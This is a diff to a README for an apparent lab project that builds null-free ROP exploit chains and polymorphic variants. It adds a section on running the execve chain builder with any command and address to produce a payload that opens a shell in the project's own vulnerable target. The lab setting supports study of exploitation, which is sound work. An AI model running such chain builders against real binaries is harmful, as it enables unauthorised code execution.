@@ -6,9 +6,9 @@ arbitrary command and `.data` address, translates arbitrary shellcode into an
 equivalent ROP chain, ports the attack to x86-64 via a stack pivot, and generates
 polymorphic (byte-distinct, functionally identical) variants.
 
-This README lets you reproduce every result presented in the report. Follow it top
-to bottom: one-time setup, then the per-session settings, then the reproduction
-commands.
+This README lets you run the tool and reproduce every result presented in the
+report. Follow it top to bottom: one-time setup, the per-session settings, how to
+run the exploit directly, then the reproduction commands.
 
 ---
 
@@ -17,13 +17,12 @@ commands.
 ```
 targets/
   vuln3.c                      source for the vulnerable target
-  build.sh                     builds vuln3-32 (and vuln3-64)
+  build.sh                     builds vuln3-32 and vuln3-64
   vuln3-32, vuln3-64           built binaries (gitignored, rebuilt on demand)
   offset_finder_tests/         extra targets for the generality test
     stack.c                    Lab 3's own vulnerable program
-    vuln_nested.c              nested-call layout
+    vuln_nested.c              nested-call layout (also built -static as vuln_nested_static for the full-pipeline test)
     vuln_doublebuf.c           two-buffer layout
-    vuln_nested_static.c       static build of vuln_nested, for the full-pipeline test
 src/
   offset_finder.py             automatic offset discovery: find_offset(binary)
   gadgets.py                   gadget finder (Capstone, backward scan from each ret)
@@ -121,7 +120,7 @@ echo "core" | sudo tee /proc/sys/kernel/core_pattern   # plain core files, not a
 ulimit -c unlimited                                    # allow core dumps in this shell
 ```
 
-Run every command in the next section from `/vagrant/src`:
+Run every command below from `/vagrant/src`:
 
 ```bash
 cd /vagrant/src
@@ -129,7 +128,39 @@ cd /vagrant/src
 
 ---
 
-## 5. Reproducing the report
+## 5. Using the tool directly
+
+Beyond reproducing the results below, the core deliverable, the parameterised
+`execve` chain builder, can be run on its own against any command and any
+null-byte-free `.data` address. From `src/`:
+
+```bash
+python3 execve_chain.py <binary> "<command>" <data_addr_hex> [seed]
+```
+
+For example:
+
+```bash
+python3 execve_chain.py ../targets/vuln3-32 "/bin//sh" 0x080da060
+```
+
+This finds the offset, builds a null-free ROP chain for the given command, and
+writes the finished payload to `./exploit_payload`. Feed that file to the target to
+trigger the exploit and get a shell:
+
+```bash
+../targets/vuln3-32 exploit_payload
+```
+
+The command and address are arbitrary: pass a different command (for example
+`"/bin//sh -c id"`) or a different `.data` address and the chain is rebuilt for it.
+The optional fourth argument is a seed for a reproducible polymorphic variant; omit
+it for fresh randomness each run. The offset-finding step inside the builder reads a
+core dump, so run it from a local-disk directory rather than the `/vagrant` share.
+
+---
+
+## 6. Reproducing the report
 
 Each step names the result it reproduces and the value to expect. All
 exploit-running scripts copy the target into a local-disk scratch directory first,
@@ -245,10 +276,11 @@ code.
 
 ---
 
-## 6. Expected-output quick reference
+## 7. Expected-output quick reference
 
 | Result | Command | Expected |
 |---|---|---|
+| Build an exploit (any command/address) | `execve_chain.py <binary> "<cmd>" <addr>` | writes `exploit_payload` |
 | Offset discovery | `offset_finder.py ../targets/vuln3-32` | 44 |
 | Offset generality | `offset_finder_test.py` | 44 / 32 / 96 / stack 36 |
 | Address safety | `robustness_test.py` | 98.5%, 18/20, 5/5 |
@@ -263,7 +295,7 @@ code.
 
 ---
 
-## 7. Troubleshooting
+## 8. Troubleshooting
 
 - Empty or missing core file: re-run the three commands in section 4. They reset on
   every reboot and every new shell.
